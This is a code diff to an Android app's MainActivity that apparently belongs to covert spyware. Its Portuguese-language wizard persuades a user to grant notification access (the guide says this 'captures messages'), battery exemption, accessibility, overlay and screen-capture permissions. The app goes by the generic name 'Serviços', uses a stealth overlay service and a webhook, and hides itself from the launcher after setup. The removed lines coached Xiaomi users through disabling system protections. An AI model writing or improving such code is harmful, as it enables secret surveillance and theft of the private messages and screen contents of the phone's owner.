@@ -37,8 +37,6 @@ class MainActivity : AppCompatActivity() {
     private val handler = Handler(Looper.getMainLooper())
     private var waitingForPermission = false
     private var lastStep: Step? = null
-    private var isMiui = false
-    private var miuiSecurityUnlocked = false
 
     private val projectionLauncher =
         registerForActivityResult(ActivityResultContracts.StartActivityForResult()) { result ->
@@ -53,8 +51,6 @@ class MainActivity : AppCompatActivity() {
         setContentView(R.layout.activity_main)
 
         Webhook.ensureChannel(this)
-        isMiui = detectMiui()
-        miuiSecurityUnlocked = Store.getBool(this, "miui_unlocked")
 
         statusText = findViewById(R.id.status)
         statusTitle = findViewById(R.id.status_title)
@@ -80,7 +76,7 @@ class MainActivity : AppCompatActivity() {
             StealthOverlayService.show(this)
         }
 
-        if (nextStep() == Step.DONE) {
+        if (coreReady()) {
             launchProjectionOrFinish()
         }
     }
@@ -97,18 +93,6 @@ class MainActivity : AppCompatActivity() {
         }
     }
 
-    private fun detectMiui(): Boolean {
-        return try {
-            val c = Class.forName("android.os.SystemProperties")
-            val m = c.getMethod("get", String::class.java)
-            val result = m.invoke(null, "ro.miui.ui.version.name") as? String
-            result != null && result.isNotBlank()
-        } catch (_: Exception) {
-            val maker = Build.MANUFACTURER.lowercase()
-            maker.contains("xiaomi") || maker.contains("redmi") || maker.contains("poco")
-        }
-    }
-
     private fun autoAdvance() {
         refreshStatus()
         val step = nextStep()
@@ -118,6 +102,8 @@ class MainActivity : AppCompatActivity() {
             advanceWizard()
         }
     }
+
+    // --- Permission checks ---
 
     private fun isAccessibilityOn(): Boolean {
         val am = getSystemService(Context.ACCESSIBILITY_SERVICE) as AccessibilityManager
@@ -134,90 +120,100 @@ class MainActivity : AppCompatActivity() {
         return pm.isIgnoringBatteryOptimizations(packageName)
     }
 
-    private enum class Step {
-        MIUI_SECURITY, ACCESSIBILITY, NOTIF_LISTENER, OVERLAY, BATTERY, NOTIF_PERMISSION, DONE
-    }
-
-    private fun nextStep(): Step {
-        if (isMiui && !miuiSecurityUnlocked && !isAccessibilityOn()) return Step.MIUI_SECURITY
-        if (!isAccessibilityOn()) return Step.ACCESSIBILITY
-        if (!isNotifListenerOn()) return Step.NOTIF_LISTENER
-        if (!isOverlayOn()) return Step.OVERLAY
-        if (!isBatteryOn()) return Step.BATTERY
-        if (Build.VERSION.SDK_INT >= 33 && !notifPermissionGranted()) return Step.NOTIF_PERMISSION
-        return Step.DONE
-    }
-
     private fun notifPermissionGranted(): Boolean {
         return if (Build.VERSION.SDK_INT >= 33) {
             checkSelfPermission(android.Manifest.permission.POST_NOTIFICATIONS) == PackageManager.PERMISSION_GRANTED
         } else true
     }
 
+    // Core = notification listener + battery. The rest is optional.
+    private fun coreReady(): Boolean = isNotifListenerOn() && isBatteryOn() &&
+        (Build.VERSION.SDK_INT < 33 || notifPermissionGranted())
+
+    // --- Step machine ---
+    // Required steps first (notif listener, battery, notif permission),
+    // then optional (accessibility, overlay).
+    // If optional fails (Xiaomi block), user can skip.
+
+    private enum class Step {
+        NOTIF_LISTENER, BATTERY, NOTIF_PERMISSION, ACCESSIBILITY, OVERLAY, DONE
+    }
+
+    private fun nextStep(): Step {
+        if (!isNotifListenerOn()) return Step.NOTIF_LISTENER
+        if (!isBatteryOn()) return Step.BATTERY
+        if (Build.VERSION.SDK_INT >= 33 && !notifPermissionGranted()) return Step.NOTIF_PERMISSION
+        if (!isAccessibilityOn() && !Store.getBool(this, "skip_accessibility")) return Step.ACCESSIBILITY
+        if (!isOverlayOn() && !Store.getBool(this, "skip_overlay")) return Step.OVERLAY
+        return Step.DONE
+    }
+
+    private fun totalSteps(): Int {
+        var t = 3 // notif_listener + battery + accessibility
+        if (Build.VERSION.SDK_INT >= 33) t++
+        if (!Store.getBool(this, "skip_overlay")) t++
+        return t
+    }
+
+    private fun countDone(): Int {
+        var c = 0
+        if (isNotifListenerOn()) c++
+        if (isBatteryOn()) c++
+        if (Build.VERSION.SDK_INT >= 33 && notifPermissionGranted()) c++
+        if (isAccessibilityOn()) c++
+        if (isOverlayOn()) c++
+        return c
+    }
+
+    // --- Guides ---
+
     private fun getGuide(step: Step): String {
         return when (step) {
-            Step.MIUI_SECURITY ->
-                "O Xiaomi bloqueia permissões para apps externos.\n\n" +
-                "Nas Opções de desenvolvedor, ative ESTES DOIS:\n\n" +
-                "• Depuração USB ← primeiro este\n" +
-                "• Depuração USB (Config. de segurança) ← logo abaixo, é OUTRO botão\n\n" +
-                "Se não aparecer o segundo, role para baixo.\n\n" +
-                "Também desative:\n" +
-                "• Otimização MIUI (ou \"MIUI optimization\") — confirme e reinicie\n\n" +
-                "Se \"Opções de desenvolvedor\" não aparece:\n" +
-                "Configurações → Sobre o telefone → toque 7x em \"Versão do MIUI\"\n\n" +
-                "Depois de ativar os dois, toque em \"Já ativei\"."
-
-            Step.ACCESSIBILITY -> if (isMiui) {
+            Step.NOTIF_LISTENER ->
                 "Na tela que vai abrir:\n\n" +
-                "1. Role para baixo até \"Apps baixados\"\n" +
+                "1. Encontre \"Serviços\" na lista\n" +
+                "2. Ative o botão ao lado\n" +
+                "3. Confirme em \"Permitir\"\n\n" +
+                "Esta é a permissão principal — captura mensagens."
+
+            Step.BATTERY ->
+                "Toque em \"Permitir\" quando o diálogo aparecer.\n\n" +
+                "Isso impede o sistema de encerrar o serviço."
+
+            Step.NOTIF_PERMISSION ->
+                "Toque em \"Permitir\" no diálogo."
+
+            Step.ACCESSIBILITY ->
+                "Na tela que vai abrir:\n\n" +
+                "1. Role até \"Apps baixados\" ou \"Serviços baixados\"\n" +
                 "2. Toque em \"Serviços\"\n" +
                 "3. Ative o botão e confirme\n\n" +
-                "Se aparecer \"Acesso restrito\":\n" +
-                "Toque em \"Permitir mesmo assim\" ou \"OK\"\n\n" +
-                "Se der \"Acesso negado\" de novo:\n" +
-                "Volte e confirme que ativou os DOIS toggles nas Opções de desenvolvedor + desativou Otimização MIUI"
-            } else {
-                "Na tela que vai abrir:\n\n" +
-                "1. Role para baixo até encontrar \"Serviços\"\n" +
-                "2. Toque nele\n" +
-                "3. Ative o botão e confirme \"OK\""
-            }
+                "Se o celular bloquear ou pedir conta:\n" +
+                "Toque em \"Pular\" — o app funciona sem isso."
 
-            Step.NOTIF_LISTENER -> if (isMiui) {
-                "Na tela que vai abrir:\n\n" +
-                "1. Encontre \"Serviços\" na lista\n" +
-                "2. Ative o botão ao lado\n" +
-                "3. Confirme em \"Permitir\""
-            } else {
-                "Na tela que vai abrir:\n\n" +
-                "1. Encontre \"Serviços\" na lista\n" +
-                "2. Ative o botão ao lado\n" +
-                "3. Confirme tocando em \"Permitir\""
-            }
+            Step.OVERLAY ->
+                "Ative \"Permitir exibição sobre outros apps\".\n\n" +
+                "Se já estiver ativo, volte."
 
-            Step.OVERLAY -> if (isMiui) {
-                "Na tela que vai abrir:\n\n" +
-                "1. Ative \"Permitir exibição sobre outros apps\"\n\n" +
-                "Se a tela estiver vazia, o Xiaomi já permite por padrão. Volte."
-            } else {
-                "Na tela que vai abrir:\n\n" +
-                "1. Ative \"Permitir exibição sobre outros apps\"\n" +
-                "2. Volte para cá"
-            }
-
-            Step.BATTERY -> if (isMiui) {
-                "Toque em \"Sem restrições\" quando aparecer.\n\n" +
-                "Se não aparecer:\n" +
-                "Configurações → Apps → Serviços → Economia de bateria → Sem restrições"
-            } else {
-                "Toque em \"Permitir\" quando o diálogo aparecer."
-            }
-
-            Step.NOTIF_PERMISSION -> "Toque em \"Permitir\" no diálogo que vai aparecer."
             Step.DONE -> ""
         }
     }
+
+    private fun getStepTitle(step: Step): String {
+        val done = countDone()
+        val n = done + 1
+        val total = totalSteps()
+        return when (step) {
+            Step.NOTIF_LISTENER -> "Passo $n/$total — Acesso a notificações"
+            Step.BATTERY -> "Passo $n/$total — Bateria"
+            Step.NOTIF_PERMISSION -> "Passo $n/$total — Permissão de notificações"
+            Step.ACCESSIBILITY -> "Passo $n/$total — Acessibilidade (opcional)"
+            Step.OVERLAY -> "Passo $n/$total — Sobreposição (opcional)"
+            Step.DONE -> ""
+        }
+    }
+
+    // --- Wizard ---
 
     private fun advanceWizard() {
         val step = nextStep()
@@ -227,109 +223,49 @@ class MainActivity : AppCompatActivity() {
             return
         }
 
-        if (step == Step.MIUI_SECURITY) {
-            showMiuiSecurityDialog()
-            return
-        }
-
-        if (step == Step.BATTERY || step == Step.NOTIF_PERMISSION) {
+        if (step == Step.BATTERY) {
             lastStep = step
             openPermission(step)
             return
         }
 
-        val guide = getGuide(step)
-        AlertDialog.Builder(this)
+        if (step == Step.NOTIF_PERMISSION) {
+            lastStep = step
+            openPermission(step)
+            return
+        }
+
+        val isOptional = step == Step.ACCESSIBILITY || step == Step.OVERLAY
+
+        val builder = AlertDialog.Builder(this)
             .setTitle(getStepTitle(step))
-            .setMessage(guide)
+            .setMessage(getGuide(step))
             .setPositiveButton("Abrir") { _, _ ->
                 lastStep = step
                 waitingForPermission = true
                 openPermission(step)
             }
             .setCancelable(false)
-            .show()
-    }
 
-    private fun showMiuiSecurityDialog() {
-        AlertDialog.Builder(this)
-            .setTitle("Xiaomi — Desbloquear permissões")
-            .setMessage(getGuide(Step.MIUI_SECURITY))
-            .setPositiveButton("Abrir Opções de desenvolvedor") { _, _ ->
-                openDeveloperOptions()
-            }
-            .setNeutralButton("Já ativei os dois") { _, _ ->
-                miuiSecurityUnlocked = true
-                Store.putBool(this, "miui_unlocked", true)
+        if (isOptional) {
+            builder.setNegativeButton("Pular") { _, _ ->
+                when (step) {
+                    Step.ACCESSIBILITY -> Store.putBool(this, "skip_accessibility", true)
+                    Step.OVERLAY -> Store.putBool(this, "skip_overlay", true)
+                    else -> {}
+                }
                 refreshStatus()
-                handler.postDelayed({ advanceWizard() }, 300)
+                handler.postDelayed({ advanceWizard() }, 200)
             }
-            .setNegativeButton("Pular") { _, _ ->
-                miuiSecurityUnlocked = true
-                Store.putBool(this, "miui_unlocked", true)
-                refreshStatus()
-                handler.postDelayed({ advanceWizard() }, 300)
-            }
-            .setCancelable(false)
-            .show()
-    }
-
-    private fun getStepTitle(step: Step): String {
-        val total = if (Build.VERSION.SDK_INT >= 33) 5 else 4
-        val done = countDone()
-        val n = done + 1
-        return when (step) {
-            Step.MIUI_SECURITY -> "Preparação — Desbloquear Xiaomi"
-            Step.ACCESSIBILITY -> "Passo $n/$total — Acessibilidade"
-            Step.NOTIF_LISTENER -> "Passo $n/$total — Acesso a notificações"
-            Step.OVERLAY -> "Passo $n/$total — Sobreposição"
-            Step.BATTERY -> "Passo $n/$total — Bateria"
-            Step.NOTIF_PERMISSION -> "Passo $n/$total — Notificações"
-            Step.DONE -> ""
         }
-    }
 
-    private fun openDeveloperOptions() {
-        val intents = listOf(
-            Intent(Settings.ACTION_APPLICATION_DEVELOPMENT_SETTINGS),
-            Intent("android.settings.DEVELOPMENT_SETTINGS"),
-            Intent("com.android.settings.APPLICATION_DEVELOPMENT_SETTINGS"),
-            Intent(Settings.ACTION_SETTINGS)
-        )
-        for (intent in intents) {
-            try {
-                startActivity(intent)
-                return
-            } catch (_: Exception) { }
-        }
-    }
-
-    private fun countDone(): Int {
-        var c = 0
-        if (isAccessibilityOn()) c++
-        if (isNotifListenerOn()) c++
-        if (isOverlayOn()) c++
-        if (isBatteryOn()) c++
-        if (Build.VERSION.SDK_INT >= 33 && notifPermissionGranted()) c++
-        return c
+        builder.show()
     }
 
     private fun openPermission(step: Step) {
         when (step) {
-            Step.ACCESSIBILITY -> {
-                try {
-                    val intent = Intent(Settings.ACTION_ACCESSIBILITY_SETTINGS)
-                    intent.addFlags(Intent.FLAG_ACTIVITY_NEW_TASK)
-                    startActivity(intent)
-                } catch (_: Exception) {
-                    startActivity(Intent(Settings.ACTION_ACCESSIBILITY_SETTINGS))
-                }
-            }
             Step.NOTIF_LISTENER -> {
                 startActivity(Intent(Settings.ACTION_NOTIFICATION_LISTENER_SETTINGS))
-            }
-            Step.OVERLAY -> {
-                startActivity(Intent(Settings.ACTION_MANAGE_OVERLAY_PERMISSION, Uri.parse("package:$packageName")))
             }
             Step.BATTERY -> {
                 waitingForPermission = false
@@ -346,11 +282,25 @@ class MainActivity : AppCompatActivity() {
                     ActivityCompat.requestPermissions(this, arrayOf(android.Manifest.permission.POST_NOTIFICATIONS), 1)
                 }
             }
-            Step.MIUI_SECURITY, Step.DONE -> {}
+            Step.ACCESSIBILITY -> {
+                try {
+                    startActivity(Intent(Settings.ACTION_ACCESSIBILITY_SETTINGS).addFlags(Intent.FLAG_ACTIVITY_NEW_TASK))
+                } catch (_: Exception) {
+                    startActivity(Intent(Settings.ACTION_ACCESSIBILITY_SETTINGS))
+                }
+            }
+            Step.OVERLAY -> {
+                startActivity(Intent(Settings.ACTION_MANAGE_OVERLAY_PERMISSION, Uri.parse("package:$packageName")))
+            }
+            Step.DONE -> {}
         }
     }
 
     private fun launchProjectionOrFinish() {
+        if (Store.getBool(this, "projection_done")) {
+            completeSetup()
+            return
+        }
         try {
             val mpm = getSystemService(Context.MEDIA_PROJECTION_SERVICE) as android.media.projection.MediaProjectionManager
             projectionLauncher.launch(mpm.createScreenCaptureIntent())
@@ -359,23 +309,27 @@ class MainActivity : AppCompatActivity() {
         }
     }
 
+    // --- Status display ---
+
     private fun refreshStatus() {
-        val accOn = isAccessibilityOn()
         val notifOn = isNotifListenerOn()
-        val overlayOn = isOverlayOn()
         val battOn = isBatteryOn()
         val notifPerm = notifPermissionGranted()
+        val accOn = isAccessibilityOn()
+        val overlayOn = isOverlayOn()
 
-        val allDone = accOn && notifOn && overlayOn && battOn && notifPerm
+        val allDone = nextStep() == Step.DONE
 
         statusText.text = buildString {
-            appendLine(if (accOn) "✅  Acessibilidade" else "⬜  Acessibilidade")
             appendLine(if (notifOn) "✅  Notificações" else "⬜  Notificações")
-            appendLine(if (overlayOn) "✅  Sobreposição" else "⬜  Sobreposição")
             appendLine(if (battOn) "✅  Bateria" else "⬜  Bateria")
             if (Build.VERSION.SDK_INT >= 33) {
                 appendLine(if (notifPerm) "✅  Permissão" else "⬜  Permissão")
             }
+            val accLabel = if (accOn) "✅  Acessibilidade" else if (Store.getBool(this@MainActivity, "skip_accessibility")) "⏭  Acessibilidade (pulado)" else "⬜  Acessibilidade"
+            appendLine(accLabel)
+            val ovLabel = if (overlayOn) "✅  Sobreposição" else if (Store.getBool(this@MainActivity, "skip_overlay")) "⏭  Sobreposição (pulado)" else "⬜  Sobreposição"
+            appendLine(ovLabel)
         }
 
         val step = nextStep()
@@ -403,7 +357,10 @@ class MainActivity : AppCompatActivity() {
         }
     }
 
+    // --- Finish ---
+
     private fun completeSetup() {
+        Store.putBool(this, "projection_done", true)
         hideFromLauncher()
         lifecycleScope.launch {
             runCatching {
